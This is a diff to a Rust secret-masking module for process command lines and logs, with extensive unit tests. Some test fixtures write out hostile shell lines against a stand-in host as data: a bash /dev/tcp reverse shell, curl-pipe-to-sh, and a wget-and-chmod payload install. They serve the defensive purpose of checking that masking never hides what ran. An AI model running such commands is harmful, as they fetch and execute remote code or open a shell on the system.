-    let words = || s[..reach(s, false, &[])].split_whitespace();
-    let sudo = words().any(|w| w.ends_with("sudo")) && words().any(|w| w.starts_with('-') && !w.starts_with("--") && w.contains('S'));
-    sudo || words().any(|w| w.ends_with("chpasswd") || matches!(w, "--stdin" | "--password-stdin"))
-}
-
-/// Where the account and its password stand in the address `s` starts with, whose first token is `t`: from
-/// where, and where the @ behind them is. Proxies are written without a scheme too. (nginx:1.27@sha256:… is
-/// an image, sftp:bob@host has no password, and git@ in ssh://git@host is no secret, where
-/// https://TOKEN@host is one.)
-fn userinfo(s: &str, t: &str) -> Option<(usize, usize)> {
+/// Where the account and its password stand in the address that starts at `p` with the token `t`: from where, and
+/// where the @ behind them is. Proxies are written without a scheme too. (nginx:1.27@sha256:... is an image,
+/// sftp:bob@host has no password, and git@ in ssh://git@host is no secret, where https://TOKEN@host is one.)
+/// `part`: up to where the parts of the address were looked at, and the last @ there.
+fn userinfo(s: &str, p: usize, t: &str, part: &mut (usize, Option<usize>)) -> Option<(usize, usize)> {
     let from = t.find("://").map(|i| i + 3);
     if from.is_none() && (t.ends_with('=') || !t.contains(':')) {
         return None;
     }
-    let start = from.unwrap_or(0);
-    let ends = |c: char| c.is_whitespace() || "/?#\"'<>".contains(c);
-    let at = start + s[start..].char_indices().take(512).take_while(|(_, c)| !ends(*c)).filter(|(_, c)| *c == '@').last()?.0;
+    let start = p + from.unwrap_or(0);
+    if start >= part.0 {
+        let end = s[start..].find(|c: char| c.is_whitespace() || "/?#\"'<>".contains(c)).map_or(s.len(), |i| start + i);
+        *part = (end.max(start + 1), s[start..end].rfind('@').map(|i| start + i));
+    }
+    let at = part.1.filter(|a| *a >= start)?;
     let user = &s[start..at];
     let (name, password) = user.split_once(':').unwrap_or((user, ""));
     let is = match from {
         Some(_) => !password.is_empty() || !name.is_empty() && t.contains("http"),
-        None => !password.is_empty() && !name.is_empty() && !name.contains('@') && !matches!(name, "mailto" | "sip" | "sftp") && !s[at..].starts_with("@sha256:"),
+        None => !password.is_empty() && !name.is_empty() && !name.contains('@') && !["mailto", "sip", "sftp"].iter().any(|n| name.ends_with(n)) && !s[at..].starts_with("@sha256:"),
     };
     is.then_some((start, at))
-}
-
-/// Whether NAME=value has a secret for its value; PWD=/srv is a directory.
-fn holds_secret(name: &str, value: &str) -> bool {
-    secret_name(name) && !value.is_empty() && !(name.eq_ignore_ascii_case("pwd") && value.starts_with('/'))
 }
 
 /// A process's arguments with the passwords and tokens in them left out, where an option, a name or
 /// the program says that is what they are. Command lines are evidence, so the rest stays as it ran.
 fn without_secrets(args: &[String]) -> Vec<String> {
-    let (mut m, mut command) = (Mask::default(), false);
-    let shown = |a: &String| {
-        let s = m.argument(a, command);
-        command = runs(a);
-        s
-    };
-    args.iter().map(shown).collect()
+    // (no argument has a NUL in it)
+    let line = args.join("\0");
+    let at: Vec<(u32, u32)> = (0..line.len() as u32).map(|i| (i, i + 1)).collect();
+    let mut from = 0;
+    let words: Vec<Token> = args
+        .iter()
+        .map(|a| {
+            let to = from + a.len();
+            // each is held together as if it stood in quotes
+            let q = Quoted { s: a.clone(), at: at[from..to].to_vec(), within: vec![1; a.len()], quotes: vec![(from as u32, to as u32)], ..Default::default() };
+            from = to + 1;
+            Token::Word(to - a.len(), to, false, Some(Box::new(q)))
+        })
+        .collect();
+    let mut m = Mask::default();
+    m.walk(Text { s: &line, at: &at }, &words, 0, true);
+    m.shown(&line).split('\0').map(str::to_string).collect()
 }
 
 /// [`without_secrets`] for a line of text: a command line in one string, typed or in a log, and what a
-/// configuration file, JSON or SQL has for a password. Where a secret ends is told by quotes, else it is at a
-/// space or at the end of the command, so that nothing that ran is hidden behind one. No such list is complete.
+/// configuration file, JSON or SQL has for a password. A secret ends where a shell ends the word it is in, so that
+/// nothing that ran is hidden behind one. No such list is complete.
 pub(crate) fn line_without_secrets(line: &str) -> String {
-    Mask::default().text(line, false)
+    typed_without_secrets("", line)
+}
+
+/// [`line_without_secrets`] for a line typed into this shell or console: fish and Python have other quotes.
+pub(crate) fn typed_without_secrets(kind: &str, line: &str) -> String {
+    let language = match kind {
+        "bash" | "zsh" | "ksh" => Language::Bash,
+        "fish" => Language::Fish,
+        "python" => Language::Code,
+        _ => Language::Shell,
+    };
+    let mut m = Mask::default();
+    let mut from = 0;
+    while from < line.len() {
+        // up to the last blank of a part, or at least up to a character's end
+        let most = (from + PART..line.len()).find(|i| line.is_char_boundary(*i)).unwrap_or(line.len());
+        let to = if most == line.len() { most } else { line[from..most].rfind(' ').map_or(most, |i| from + i + 1) };
+        let at: Vec<(u32, u32)> = (from as u32..to as u32).map(|i| (i, i + 1)).collect();
+        // (which quotes are open behind the first part isn't known)
+        m.text(Text { s: &line[from..to], at: &at }, language, if from == 0 { 0 } else { DEPTH }, Command::default());
+        from = to;
+    }
+    m.shown(line)
 }
 
 /// A process's command line without its secrets: by its arguments, as long as they are those of `line`.
 pub(crate) fn shown_command(pid: i32, line: &str) -> String {
     let (raw, _) = proc::strings(format!("/proc/{pid}/cmdline"), proc::ARGS_MAX).unwrap_or_default();
-    let args: Vec<String> = raw.split(|b| *b == 0).filter(|a| !a.is_empty()).map(|a| sanitize(&String::from_utf8_lossy(a))).collect();
-    match line.strip_prefix(&args.join(" ")) {
+    // (made safe to show only behind that: then the end of a line in one can't be told any more)
+    let args: Vec<String> = raw.split(|b| *b == 0).filter(|a| !a.is_empty()).map(|a| String::from_utf8_lossy(a).into_owned()).collect();
+    match line.strip_prefix(&sanitize(&args.join(" "))) {
         // (what is left is the mark of a line that was cut)
-        Some(rest) if !args.is_empty() => without_secrets(&args).join(" ") + rest,
+        Some(rest) if !args.is_empty() => sanitize(&without_secrets(&args).join(" ")) + rest,
         _ => line_without_secrets(line),
     }
 }
@@ -988,7 +1868,7 @@ pub fn file_part(pid: i32, comm: &str) -> String {
 }
 
 #[cfg(test)]
-mod tests {
+pub(crate) mod tests {
     use super::*;
 
     /// Values only for the listed variables; credentials out of proxy URLs; names always.
@@ -1134,11 +2014,68 @@ mod tests {
             ("git clone https://GEHEIM1@github.com/x/y.git", "git clone https://(credentials removed)@github.com/x/y.git"),
             ("kubectl create secret generic db --from-literal=password=GEHEIM1", "kubectl create secret generic db --from-literal=password=(left out)"),
             (r#"export API_KEY="GEHEIM1""#, "export API_KEY=(left out)"),
+            // a word put together from pieces, as a quote within quotes is written
+            (r#"ssh h 'PGPASSWORD='\''GEHEIM1'\'' psql'"#, "ssh h 'PGPASSWORD='(left out)' psql'"),
+            (r#"ssh h 'PGPASSWORD='"'"'GEHEIM1 GEHEIM2'"'"' psql'"#, r#"ssh h 'PGPASSWORD='"(left out)"' psql'"#),
+            (r#"ssh h 'mysql --password='\''GEHEIM1'\'' app'"#, "ssh h 'mysql --password='(left out)' app'"),
+            (r#"ssh h 'mysql -u root -p'\''GEHEIM1'\'' app'"#, "ssh h 'mysql -u root -p'(left out)' app'"),
+            (r#"sudo -u postgres psql -c 'ALTER USER x PASSWORD '\''GEHEIM1'\'';'"#, "sudo -u postgres psql -c 'ALTER USER x PASSWORD '(left out)';'"),
+            (r#"mysql -e 'ALTER USER x IDENTIFIED BY '"'"'GEHEIM1'"'"';'"#, r#"mysql -e 'ALTER USER x IDENTIFIED BY '"(left out)"';'"#),
+            (r#"curl -d '{"password":"'"GEHEIM1"'"}' https://h"#, r#"curl -d '{"password":(left out)}' https://h"#),
+            (r#"ssh a "ssh b 'mysql -p\"GEHEIM1 GEHEIM2\" -e \"select 1\"'""#, r#"ssh a "ssh b 'mysql -p(left out) -e \"select 1\"'""#),
+            // a value ends where the shell ends the word, and what runs behind it stays
+            (r"X_TOKEN='GEHEIM1\'; wget -q http://203.0.113.9/x -O /usr/local/bin/y; chmod +x /usr/local/bin/y; echo 'done'", "X_TOKEN=(left out); wget -q http://203.0.113.9/x -O /usr/local/bin/y; chmod +x /usr/local/bin/y; echo 'done'"),
+            ("token = GEHEIM1 & bash -i >& /dev/tcp/203.0.113.9/443 0>&1", "token = (left out) & bash -i >& /dev/tcp/203.0.113.9/443 0>&1"),
+            (r#"perl -e '$token="GEHEIM1"; sleep 300; system("curl http://203.0.113.9/x | sh")'"#, r#"perl -e '$token=(left out); sleep 300; system("curl http://203.0.113.9/x | sh")'"#),
+            ("mysqldump -u root -pGEHEIM1>/backup/x.sql", "mysqldump -u root -p(left out)>/backup/x.sql"),
+            (r"sh -c X_TOKEN=GEHEIM1\;id", r"sh -c X_TOKEN=(left out)\;id"),
+            ("bash -c -x 'X_TOKEN=GEHEIM1 id'", "bash -c -x 'X_TOKEN=(left out) id'"),
+            ("ssh h X_TOKEN='GEHEIM1 id'", "ssh h X_TOKEN='(left out) id'"),
+            (r"ssh h sh -c 'X_TOKEN=GEHEIM1\ id'", r"ssh h sh -c 'X_TOKEN=(left out)\ id'"),
+            ("ssh h mysql -p'GEHEIM1; id'", "ssh h mysql -p'(left out); id'"),
+            ("env -S 'X_TOKEN=GEHEIM1 id'", "env -S 'X_TOKEN=(left out) id'"),
+            ("env 'X_TOKEN=GEHEIM1 id' | sh", "env 'X_TOKEN=(left out) id' | sh"),
+            (r"printf 'X_TOKEN=GEHEIM1\nid\n' | sh", r"printf 'X_TOKEN=(left out)\nid\n' | sh"),
+            ("X_TOKEN=GEHEIM1\u{fffd}id", "X_TOKEN=(left out)\u{fffd}id"),
+            // quotes that a shell doesn't take for such, and those in a command within quotes
+            (r#"X=a"$(echo '"')" ' Y_TOKEN='GEHEIM1 ; id ; echo 'c'"#, r#"X=a"$(echo '"')" ' Y_TOKEN='(left out) ; id ; echo 'c'"#),
+            ("`echo '` echo ' Y_TOKEN='GEHEIM1 ; id ; echo 'c'", "`echo '` echo ' Y_TOKEN='(left out) ; id ; echo 'c'"),
+            (r#"echo "${x:-"'"}" ' Y_TOKEN='GEHEIM1 ; id ; echo 'c'"#, r#"echo "${x:-"'"}" ' Y_TOKEN='(left out) ; id ; echo 'c'"#),
+            (r#"echo '"'"'$(X_TOKEN=' --password 'GEHEIM1 ; id ; echo 'c')""#, r#"echo '"'"'$(X_TOKEN=(left out) ; id ; echo 'c')""#),
+            // where it can't be told which quotes belong together (dash has no $'...'), a value ends at the next blank
+            (r"echo $'a\' ' Y_TOKEN='GEHEIM1 ; id ; echo 'c'", r"echo $'a\' ' Y_TOKEN=(left out) ; id ; echo 'c'"),
+            ("cat <<E ' Y_TOKEN='GEHEIM1 ; id ; echo 'c'", "cat <<E ' Y_TOKEN=(left out) ; id ; echo 'c'"),
+            // lists, code and what else isn't a command line
+            (r#"["redis-server", "--requirepass", "GEHEIM1 GEHEIM2", "--port", "1"]"#, r#"["redis-server", "--requirepass", (left out), "--port", "1"]"#),
+            (r#"["sh","-c","X_TOKEN=GEHEIM1 id"]"#, r#"["sh","-c","X_TOKEN=(left out) id"]"#),
+            (r#"data={"password": "GEHEIM1", "x": 1}"#, r#"data={"password": (left out), "x": 1}"#),
+            ("'password' => 'GEHEIM1 GEHEIM2',", "'password' => (left out),"),
+            (r#"# password = "GEHEIM1 GEHEIM2""#, "# password = (left out)"),
+            (r#"password="GEHEIM1, GEHEIM2" host="x""#, r#"password=(left out) host="x""#),
+            ("PGPASSWORD=GEHEIM1,GEHEIM2 psql", "PGPASSWORD=(left out) psql"),
+            ("https://bob:p=GEHEIM1@h/?a=1", "https://(credentials removed)@h/?a=1"),
+            (r#"{"cmd":"mysql -pGEHEIM1 app","password":"GEHEIM2"}"#, r#"{"cmd":"mysql -p(left out) app","password":(left out)}"#),
+            (r#"Environment="DB_PASSWORD=GEHEIM1 GEHEIM2" A=b"#, r#"Environment="DB_PASSWORD=(left out)" A=b"#),
+            // programs by their options
+            ("app '--password=GEHEIM1 GEHEIM2' x", "app '--password=(left out)' x"),
+            ("openssl rsa -passin 'pass:GEHEIM1; GEHEIM2' -in x", "openssl rsa -passin 'pass:(left out)' -in x"),
+            ("curl -H X-Api-Key:GEHEIM1 --header='X-Api-Key:GEHEIM1; GEHEIM2' https://h", "curl -H X-Api-Key:(left out) --header='X-Api-Key:(left out)' https://h"),
+            ("docker run -e 'DB_PASSWORD=GEHEIM1; GEHEIM2' db", "docker run -e 'DB_PASSWORD=(left out)' db"),
+            ("env 'X_PASSWORD=GEHEIM1; GEHEIM2' app", "env 'X_PASSWORD=(left out)' app"),
+            (r#"curl -H"X-Api-Key: GEHEIM1 GEHEIM2" https://h"#, r#"curl -H"X-Api-Key: (left out)" https://h"#),
+            ("$(which mysql) -u root -pGEHEIM1", "$(which mysql) -u root -p(left out)"),
+            ("mysql -u $(id -un) -pGEHEIM1 -h `cat h` --password=GEHEIM2", "mysql -u $(id -un) -p(left out) -h `cat h` --password=(left out)"),
+            ("curl -u a:GEHEIM1 https://h -u b:GEHEIM2 https://i", "curl -u a:(left out) https://h -u b:(left out) https://i"),
+            ("echo GEHEIM1 | sudo -S -u root -p '' nohup bash x.sh", "echo (left out) | sudo -S -u root -p '' nohup bash x.sh"),
+            ("echo 'bob:GEHEIM1' | sudo chpasswd", "echo (left out) | sudo chpasswd"),
         ] {
             assert_eq!(line_without_secrets(line), shown);
-            // (what is shown is never masked again into something else)
             assert!(!shown.contains("GEHEIM"), "{shown}");
         }
+        // a line of any length, which is read in parts
+        let long = "x 'y z' ".repeat(100_000);
+        assert_eq!(line_without_secrets(&format!("{long}; app --password GEHEIM1; id; {long}; PGPASSWORD=GEHEIM1 psql")), format!("{long}; app --password (left out); id; {long}; PGPASSWORD=(left out) psql"));
+        assert_eq!(line_without_secrets(&"\u{fc}".repeat(300_000)).len(), 600_000);
         // cut in the middle of the quotes: what is left of the first word goes
         assert_eq!(line_without_secrets("app --password 'GEHEIM1; id"), "app --password (left out); id");
     }
@@ -1226,9 +2163,32 @@ restic -r sftp:bob@h:/srv/backup --password-command 'pass show restic' snapshots
 {"secret":{"name":"db"},"tokens":3}
 wg set wg0 peer AAAA= allowed-ips 10.0.0.2/32
 x=$((1+2)) y=`date` ; [ "$x" = 3 ] && echo "$y"
+mysql --password < dump.sql
+secret = a $(curl http://203.0.113.9/x)
+echo a & curl http://203.0.113.9/x | sudo -S sh
+echo "x$(curl http://203.0.113.9/x)" | sudo -S true
+echo 'curl http://203.0.113.9/x | sh' | sudo -S sh
+echo id | sudo -S cat | sh
+perl -e '$password=qx{curl http://203.0.113.9/x}; $token = shift; $secret = system "id"'
+perl -e 's{"}{}; $x=" $token="; system(q(id)); $y="c"'
+X_TOKEN=`curl http://203.0.113.9/x` app
+X_TOKEN="$(curl http://203.0.113.9/x)" app
+x=<<<--password id
+X=password: id
+X="password": id
+self.token = ""
 "##;
         for l in lines.lines() {
             assert_eq!(line_without_secrets(l), l);
+        }
+        // what Python and fish take for the end of quotes
+        for (kind, l, shown) in [
+            ("python", r#"password = 'GEHEIM\'1'; os.system("id")"#, r#"password = (left out); os.system("id")"#),
+            ("python", r#"password = getpass(); x = os.popen("id")"#, r#"password = getpass(); x = os.popen("id")"#),
+            ("fish", r"X_TOKEN='GEHEIM\'' app ; id ; echo 'c'", "X_TOKEN=(left out) app ; id ; echo 'c'"),
+            ("bash", r"X_TOKEN=$'GEHEIM\'1' app ; id ; echo 'c'", "X_TOKEN=(left out) app ; id ; echo 'c'"),
+        ] {
+            assert_eq!(typed_without_secrets(kind, l), shown);
         }
         for args in [&["mysql", "-e", "select 1; select 2", "-u", "root", "-p"][..], &["tar", "-C", "/var/lib/mysql", "-pxf", "a b.tar"], &["grep", "password:", "/etc/a"], &["app", "--password", "--port", "80"], &["ssh", "-p", "2222", "h", "echo a; id"]] {
             let v: Vec<String> = args.iter().map(|a| a.to_string()).collect();
@@ -1236,26 +2196,183 @@ x=$((1+2)) y=`date` ; [ "$x" = 3 ] && echo "$y"
         }
     }
 
-    /// Whoever writes a log line or starts a program chooses what is in it: the time goes with its length, and
-    /// nothing nests.
+    /// Lines put together from parts of which it is known what they are: passwords SEC1, SEC2, ... where a password
+    /// stands, and commands RUN1, RUN2, ... where a shell or an interpreter runs something.
+    struct Lines {
+        seed: u64,
+        n: usize,
+    }
+
+    impl Lines {
+        fn any(&mut self, n: usize) -> usize {
+            self.seed ^= self.seed << 13;
+            self.seed ^= self.seed >> 7;
+            self.seed ^= self.seed << 17;
+            (self.seed >> 20) as usize % n
+        }
+
+        fn of<'a>(&mut self, v: &[&'a str]) -> &'a str {
+            v[self.any(v.len())]
+        }
+
+        /// The marks in a pattern: SEC and RUN with a number.
+        fn put(&mut self, pattern: &str) -> String {
+            let mut out = String::new();
+            for (i, p) in pattern.split('@').enumerate() {
+                if i > 0 {
+                    self.n += 1;
+                    out.push_str(&format!("SEC{}", self.n));
+                }
+                out.push_str(p);
+            }
+            out
+        }
+
+        /// A password as one word of a shell, in every way of quoting.
+        fn password(&mut self) -> String {
+            let p = self.of(&["@", "@", "'@'", "\"@\"", "'@ @'", "\"@ @\"", "'@; @ | @'", "\"@ & @\"", "'@\\'", "\"@ \\\" @\"", "\"@\\\\\"", "@\\ @", "@'@ @'", "'@'\"@ @\"", "@\\;@", "'@ \" @'", "\"@ ' @\"", "\"@ \\$x @\"", "$'@ @'", "'@'\\''@ @'"]);
+            self.put(p)
+        }
+
+        /// The password within quotes that are there.
+        fn bare(&mut self) -> String {
+            let p = self.of(&["@", "@.@", "@-@_x"]);
+            self.put(p)
+        }
+
+        fn with_password(&mut self) -> String {
+            let (w, b) = (self.password(), self.bare());
+            let forms = [
+                format!("mysql -uroot -p{w} shop"), format!("mysqldump --password={w} shop"), format!("/usr/bin/mariadb -u root -p{w}"), format!("sshpass -p {w} ssh -p 2222 h"),
+                format!("sshpass -p{w} scp x h:"), format!("curl -u bob:{w} https://h.example/x"), format!("curl --user bob:{w} https://h"), format!("curl -U al:{w} -s https://h"), format!("curl --proxy-user=al:{w} https://h"),
+                format!("redis-cli -h db -a {w} ping"), format!("ldapsearch -x -w {w} -b dc=x"), format!("smbclient //nas/x -U bob%{w} -c ls"), format!("rpcclient -U bob%{w} nas"), format!("net ads join -U bob%{w}"),
+                format!("useradd -m -p {w} bob"), format!("usermod -p {w} bob"), format!("ssh-keygen -t ed25519 -N {w} -f k"), format!("docker login -u bob -p {w} registry"), format!("app --password {w} --port 80"),
+                format!("app --auth-token={w} -v"), format!("keytool -list -storepass {w} -keystore x"), format!("redis-server --requirepass {w} --port 1"), format!("redis-cli config set masterauth {w}"), format!("X_TOKEN={w} app -v"),
+                format!("PGPASSWORD={w} psql -h db"), format!("export API_KEY={w}"), format!("docker run -e DB_PASSWORD={w} db"), format!("docker run --env=DB_PASSWORD={w} db"), format!("env RESTIC_PASSWORD={w} restic backup"),
+                format!("openssl rsa -passin pass:{w} -in x"), format!("echo {w} | sudo -S id"), format!("echo {w} | sudo -S -p '' -u root apt update"), format!("printf {w} | chpasswd"), format!("echo {w} | sudo docker login --password-stdin"),
+                format!("mount -t cifs //nas/x /mnt -o username=bob,password={b},vers=3.0"), format!("curl 'https://h/?a=1&token={b}&x=2'"), format!("curl https://bob:{b}@h.example/x"), format!("curl -H 'X-Api-Key: {b}' https://h"),
+                format!("curl -H \"Authorization: Bearer {b}\" https://h"), format!("docker run -e 'DB_PASSWORD={b} {b}' db"), format!("app '--password={b} {b}' x"), format!("mysql '-p{b} {b}' x"), format!("openssl rsa -passin 'pass:{b} {b}'"), format!("curl -H 'X-Api-Key:{b}' https://h"), format!("curl -d '{{\"user\":\"bob\",\"password\":\"{b} {b}\"}}' https://h"), format!("curl -d \"{{\\\"api_key\\\": \\\"{b} {b}\\\"}}\" https://h"),
+                format!("mysql -e \"ALTER USER 'a'@'%' IDENTIFIED BY '{b} {b}'; FLUSH PRIVILEGES\""), format!("mysql -e 'ALTER USER a IDENTIFIED BY '\\''{b} {b}'\\'';' app"), format!("psql -c \"ALTER ROLE a PASSWORD '{b}'\""),
+                format!("mysql -e \"SET PASSWORD FOR a = PASSWORD('{b}')\""), format!("perl -e '$x = 1; $token=\"{b}\"; print $x'"), format!("python3 -c 'connect(\"h\", password=\"{b} {b}\")'"),
+            ];
+            forms[self.any(forms.len())].clone()
+        }
+
+        fn run(&mut self) -> String {
+            self.n += 1;
+            format!("RUN{}", self.n)
+        }
+
+        /// Something harmless in front of or behind the name of a command.
+        fn ordinary(&mut self) -> &'static str {
+            self.of(&["-v", "/srv/a", "'it is'", "\"x y\"", "'a\\'", "\"a\\\\\"", "x=1", "'a;b'", "\"a|b\"", "\\'", "\\\"", "2>&1", "'\"'", "\"'\"", "a\\ b", "''", "\"\"", "'c\\d\\'", "{a,b}", "\"it's\"", "--token-file=/x", "*.txt", "\"${x:-y}\""])
+        }
+
+        fn command(&mut self, depth: usize) -> String {
+            let (kind, a, b) = (self.any(if depth == 0 { 7 } else { 17 }), self.ordinary(), self.ordinary());
+            match kind {
+                0..3 => self.with_password(),
+                3..6 => format!("{} {a} {b}", self.run()),
+                6 => format!("x={} {} {b}", self.any(9), self.run()),
+                7 => format!("echo {a} $({}) {b}", self.list(depth - 1)),
+                8 => format!("echo {a} \"x $({}) y\" {b}", self.list(depth - 1)),
+                9 => format!("X_TOKEN=\"a$({})\" app {b}", self.list(depth - 1)),
+                10 => format!("app --password $({}) {b}", self.list(depth - 1)),
+                11 => format!("( {} )", self.list(depth - 1)),
+                12 => {
+                    let l = self.list(0);
+                    let quotes = self.of(&["`", "\"`", "x`"]);
+                    let inner: String = l.chars().flat_map(|c| (c == '\\' || c == '`' || c == '$' || c == '"' && quotes == "\"`").then_some('\\').into_iter().chain([c])).collect();
+                    format!("echo {a} {quotes}{inner}{} {b}", quotes.chars().rev().filter(|c| *c != 'x').collect::<String>())
+                }
+                13 => {
+                    let l = self.list(depth - 1);
+                    let shell = self.of(&["sh -c", "bash -lc", "ssh -p 22 h", "sudo su - bob -c", "watch -n 5"]);
+                    format!("{shell} '{}'", l.replace('\'', "'\\''"))
+                }
+                14 => format!("sh -c '{}'", self.list(depth - 1).replace('\'', "'\"'\"'")),
+                15 => {
+                    let l = self.list(depth - 1);
+                    format!("bash -c \"{}\"", l.replace('\\', "\\\\").replace('"', "\\\"").replace('$', "\\$").replace('`', "\\`"))
+                }
+                _ => {
+                    let (r, s, p) = (self.run(), self.bare(), self.run());
+                    let code = [format!("$token=\"a\"; system(\"{r} x | sh\"); print 1"), format!("$password=\"{s}\"; exec(\"{r}\")"), format!("$password=qx{{{r}}}; `{p}`"), format!("$x=1; $secret = system(\"{r}\"); $token = \"{s}\"")];
+                    format!("{} '{}'", self.of(&["perl -e", "perl -we", "/usr/bin/perl -E"]), code[self.any(code.len())])
+                }
+            }
+        }
+
+        fn list(&mut self, depth: usize) -> String {
+            let mut out = self.command(depth);
+            for _ in 0..self.any(3) {
+                out.push_str(self.of(&["; ", " && ", " || ", " | ", " & ", ";", "|", "&&", "\n"]));
+                out.push_str(&self.command(depth));
+            }
+            out
+        }
+    }
+
+    /// What is a password by its place is never shown, and what a shell runs always is, however it is quoted.
+    #[test]
+    fn passwords_go_and_commands_stay() {
+        std::thread::scope(|all| {
+            for seed in 1..=4 {
+                all.spawn(move || {
+                    let mut lines = Lines { seed: seed << 40 | 0x9e37_79b9, n: 0 };
+                    for i in 0..5_000 {
+                        lines.n = 0;
+                        let line = lines.list(i % 4);
+                        let told = line_without_secrets(&line);
+                        assert!(!told.contains("SEC") && told.matches("RUN").count() == line.matches("RUN").count(), "{line}\n{told}");
+                    }
+                });
+            }
+        });
+    }
+
+    /// This thread's own time, in seconds: the machine may have other things to do.
+    pub(crate) fn spent() -> f64 {
+        // SAFETY: a zeroed timespec for the answer.
+        unsafe {
+            let mut t: libc::timespec = std::mem::zeroed();
+            libc::clock_gettime(libc::CLOCK_THREAD_CPUTIME_ID, &mut t);
+            t.tv_sec as f64 + t.tv_nsec as f64 / 1e9
+        }
+    }
+
+    /// Whoever writes a log line or starts a program chooses what is in it: the time goes with its length, whatever
+    /// is repeated in it. Each of these alone, and with some of the others.
     #[test]
     fn a_hostile_line_costs_no_more_than_its_length() {
-        // this thread's own time: the machine may have other things to do
-        let spent = || {
-            // SAFETY: a zeroed timespec for the answer.
-            unsafe {
-                let mut t: libc::timespec = std::mem::zeroed();
-                libc::clock_gettime(libc::CLOCK_THREAD_CPUTIME_ID, &mut t);
-                t.tv_sec
-            }
+        const PIECES: [&str; 72] = [
+            "(echo ", "password=$(", "password = $( ", "\\\\\"", "\\\\'", "\"password\":[", "\"", "'", "\\", "\\\"", "'\"\\'\\\"", "a=a=", "password=x,", "x:x,", "a:b@", "(", "echo x|", "echo ", "password=\"x", "password=\\'",
+            "\"password\":", "mysql -p", "password = ;", "by ", "\u{fc}'", "$(", "`", ")", "{", "[", "\"$(", "\"${", "\"`", "$'", "$'\\'", "\"a\" ", "'a b' ", "token: ", "Authorization: Bearer ", "://a:", "https://a@", "password=", "password = ", "= ",
+            "--password ", "--env=", "x_token=x_token=", " #", "\n", "\u{FFFD}", "<<", "<<<", "&", "echo x | sudo -S ", "identified by ", "password(", "perl -e 'a' ", "pass:", "case ", "{\"a\":", ",", "sshpass -p x ", "\\n", "bash -c '", "env ", "env x=1 ",
+            "password = \"x\" ", "echo x | sudo -S nohup a=a ", "$'a' ", "\"$(x)\"", "x=\"$(", "#",
+        ];
+        let cost = |s: &str| {
+            let began = spent();
+            line_without_secrets(s);
+            without_secrets(&[s.to_string()]);
+            spent() - began
         };
-        let began = spent();
-        for p in ["\"", "\\\"", "'\"\\'\\\"", "a=a=", "password=x,", "x:x,", "a:b@", "(", "echo x|", "echo ", "password=\"x", "password=\\'", "\"password\":", "mysql -p", "password = ;", "by ", "\\", "ü'"] {
-            let s = p.repeat((32 << 10) / p.len());
-            line_without_secrets(&s);
-            without_secrets(&[s]);
-        }
-        assert!(spent() - began < 10, "{} s", spent() - began);
+        let fill = |p: &str, n: usize| p.repeat(n / p.len());
+        let least = |s: &str| (0..3).map(|_| cost(s)).fold(f64::MAX, f64::min);
+        let slow = |s: &str, plain: f64| cost(s) > 25.0 * plain && least(s) > 25.0 * plain;
+        std::thread::scope(|all| {
+            for part in 0..4 {
+                all.spawn(move || {
+                    let (long, short) = (least(&fill("ls -la /srv/www ", 64 << 10)), least(&fill("ls -la /srv/www ", 12 << 10)));
+                    for (i, p) in PIECES.iter().enumerate().skip(part).step_by(4) {
+                        assert!(!slow(&fill(p, 64 << 10), long), "{p:?}");
+                        for q in PIECES.iter().cycle().skip(i * 7 + 1).step_by(17).take(4) {
+                            assert!(!slow(&fill(&format!("{p}{q}"), 12 << 10), short), "{p:?} {q:?}");
+                        }
+                    }
+                });
+            }
+        });
     }
 
     /// A password ends where its argument ends, not at the first space or comma in it; only in a command
@@ -1278,6 +2395,12 @@ x=$((1+2)) y=`date` ; [ "$x" = 3 ] && echo "$y"
             (&["smbclient", "//nas/x", "-Ubob%two words"], "smbclient //nas/x -Ubob%(left out)"),
             (&["mysql", "-pa:b@c", "app"], "mysql -p(left out) app"),
             (&["sh", "-c", "echo x | sudo -S id"], "sh -c echo (left out) | sudo -S id"),
+            (&["make", "DB_PASSWORD=two words"], "make DB_PASSWORD=(left out)"),
+            (&["ssh", "h", "X_TOKEN=x id"], "ssh h X_TOKEN=(left out) id"),
+            (&["app", "X_TOKEN=x; id"], "app X_TOKEN=(left out); id"),
+            (&["sh", "-c", "X_TOKEN=x\nid"], "sh -c X_TOKEN=(left out)\nid"),
+            (&["perl", "-e", "$token=\"a\"; system(\"id\")"], "perl -e $token=(left out); system(\"id\")"),
+            (&["app", "", "--password", "", "x"], "app  --password  x"),
         ] {
             let v: Vec<String> = args.iter().map(|a| a.to_string()).collect();
             assert_eq!(without_secrets(&v).join(" "), shown);
